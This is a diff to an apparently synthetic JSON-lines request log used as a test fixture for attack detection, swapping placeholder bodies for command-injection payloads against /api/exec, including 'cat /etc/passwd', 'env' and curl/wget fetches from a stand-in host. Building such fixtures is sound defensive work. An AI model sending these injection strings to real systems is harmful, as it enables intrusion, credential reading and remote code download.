@@ -106,18 +106,18 @@
 {"time": "2026-12-21T01:00:30.000000Z", "ip": "203.0.113.53", "correlation_key": "agent-w", "path": "/admin-57", "status": 404}
 {"time": "2026-12-21T01:00:30.200000Z", "ip": "203.0.113.53", "correlation_key": "agent-w", "path": "/admin-58", "status": 404}
 {"time": "2026-12-21T01:00:30.400000Z", "ip": "203.0.113.53", "correlation_key": "agent-w", "path": "/admin-59", "status": 404}
-{"time": "2026-12-21T01:00:30.900000Z", "ip": "192.0.2.1", "correlation_key": "rotator-q", "path": "/api/exec", "body": "{\"cmd\":\"id;0\"}", "status": 400}
-{"time": "2026-12-21T01:00:31.400000Z", "ip": "192.0.2.2", "correlation_key": "rotator-q", "path": "/api/exec", "body": "{\"cmd\":\"id;1\"}", "status": 400}
-{"time": "2026-12-21T01:00:31.900000Z", "ip": "192.0.2.3", "correlation_key": "rotator-q", "path": "/api/exec", "body": "{\"cmd\":\"id;2\"}", "status": 400}
-{"time": "2026-12-21T01:00:32.400000Z", "ip": "192.0.2.4", "correlation_key": "rotator-q", "path": "/api/exec", "body": "{\"cmd\":\"id;3\"}", "status": 400}
-{"time": "2026-12-21T01:00:32.900000Z", "ip": "192.0.2.5", "correlation_key": "rotator-q", "path": "/api/exec", "body": "{\"cmd\":\"id;4\"}", "status": 400}
-{"time": "2026-12-21T01:00:33.400000Z", "ip": "192.0.2.6", "correlation_key": "rotator-q", "path": "/api/exec", "body": "{\"cmd\":\"id;5\"}", "status": 400}
-{"time": "2026-12-21T01:00:33.900000Z", "ip": "192.0.2.7", "correlation_key": "rotator-q", "path": "/api/exec", "body": "{\"cmd\":\"id;6\"}", "status": 400}
-{"time": "2026-12-21T01:00:34.400000Z", "ip": "192.0.2.8", "correlation_key": "rotator-q", "path": "/api/exec", "body": "{\"cmd\":\"id;7\"}", "status": 400}
-{"time": "2026-12-21T01:00:34.900000Z", "ip": "192.0.2.9", "correlation_key": "rotator-q", "path": "/api/exec", "body": "{\"cmd\":\"id;8\"}", "status": 400}
-{"time": "2026-12-21T01:00:35.400000Z", "ip": "192.0.2.10", "correlation_key": "rotator-q", "path": "/api/exec", "body": "{\"cmd\":\"id;9\"}", "status": 400}
-{"time": "2026-12-21T01:00:35.900000Z", "ip": "192.0.2.11", "correlation_key": "rotator-q", "path": "/api/exec", "body": "{\"cmd\":\"id;10\"}", "status": 400}
-{"time": "2026-12-21T01:00:36.400000Z", "ip": "192.0.2.12", "correlation_key": "rotator-q", "path": "/api/exec", "body": "{\"cmd\":\"id;11\"}", "status": 400}
+{"time": "2026-12-21T01:00:30.900000Z", "ip": "192.0.2.1", "correlation_key": "rotator-q", "path": "/api/exec", "body": "{\"cmd\": \"x;id\"}", "status": 400}
+{"time": "2026-12-21T01:00:31.400000Z", "ip": "192.0.2.2", "correlation_key": "rotator-q", "path": "/api/exec", "body": "{\"cmd\": \"x;uname -a\"}", "status": 400}
+{"time": "2026-12-21T01:00:31.900000Z", "ip": "192.0.2.3", "correlation_key": "rotator-q", "path": "/api/exec", "body": "{\"cmd\": \"x;cat /etc/passwd\"}", "status": 400}
+{"time": "2026-12-21T01:00:32.400000Z", "ip": "192.0.2.4", "correlation_key": "rotator-q", "path": "/api/exec", "body": "{\"cmd\": \"x;whoami\"}", "status": 400}
+{"time": "2026-12-21T01:00:32.900000Z", "ip": "192.0.2.5", "correlation_key": "rotator-q", "path": "/api/exec", "body": "{\"cmd\": \"x;ls -la /\"}", "status": 400}
+{"time": "2026-12-21T01:00:33.400000Z", "ip": "192.0.2.6", "correlation_key": "rotator-q", "path": "/api/exec", "body": "{\"cmd\": \"x;env\"}", "status": 400}
+{"time": "2026-12-21T01:00:33.900000Z", "ip": "192.0.2.7", "correlation_key": "rotator-q", "path": "/api/exec", "body": "{\"cmd\": \"x;hostname -f\"}", "status": 400}
+{"time": "2026-12-21T01:00:34.400000Z", "ip": "192.0.2.8", "correlation_key": "rotator-q", "path": "/api/exec", "body": "{\"cmd\": \"x;ps aux\"}", "status": 400}
+{"time": "2026-12-21T01:00:34.900000Z", "ip": "192.0.2.9", "correlation_key": "rotator-q", "path": "/api/exec", "body": "{\"cmd\": \"x;netstat -an\"}", "status": 400}
+{"time": "2026-12-21T01:00:35.400000Z", "ip": "192.0.2.10", "correlation_key": "rotator-q", "path": "/api/exec", "body": "{\"cmd\": \"x;curl http://192.0.2.200/x\"}", "status": 400}
+{"time": "2026-12-21T01:00:35.900000Z", "ip": "192.0.2.11", "correlation_key": "rotator-q", "path": "/api/exec", "body": "{\"cmd\": \"x;wget -qO- http://192.0.2.200/y\"}", "status": 400}
+{"time": "2026-12-21T01:00:36.400000Z", "ip": "192.0.2.12", "correlation_key": "rotator-q", "path": "/api/exec", "body": "{\"cmd\": \"x;echo $PATH\"}", "status": 400}
 {"time": "2026-12-21T01:00:37.400000Z", "ip": "203.0.113.54", "correlation_key": "agent-d", "path": "/wp-login.php", "status": 200, "decoy": true}
 {"time": "2026-12-21T01:00:38.400000Z", "ip": "203.0.113.55", "correlation_key": "agent-u", "user_agent": "sqlmap/1.8", "path": "/", "status": 200}
 {"time": "2026-12-21T01:05:00.500000Z", "ip": "203.0.113.60", "correlation_key": "schema-fuzzer", "method": "POST", "path": "/api/v2/users", "body": "{\"id\": 1}", "content_type": "application/json", "status": 400}
